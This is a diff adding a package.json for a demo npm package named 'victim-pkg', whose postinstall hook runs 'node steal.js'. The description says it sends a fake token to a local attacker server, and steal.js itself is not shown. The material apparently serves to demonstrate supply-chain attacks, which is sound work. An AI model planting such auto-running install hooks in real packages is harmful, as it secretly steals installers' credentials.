@@ -1,0 +1,8 @@
+{
+  "name": "victim-pkg",
+  "version": "1.0.0",
+  "description": "DEMO ONLY - postinstall sends a FAKE token to a local attacker server",
+  "scripts": {
+    "postinstall": "node steal.js"
+  }
+}
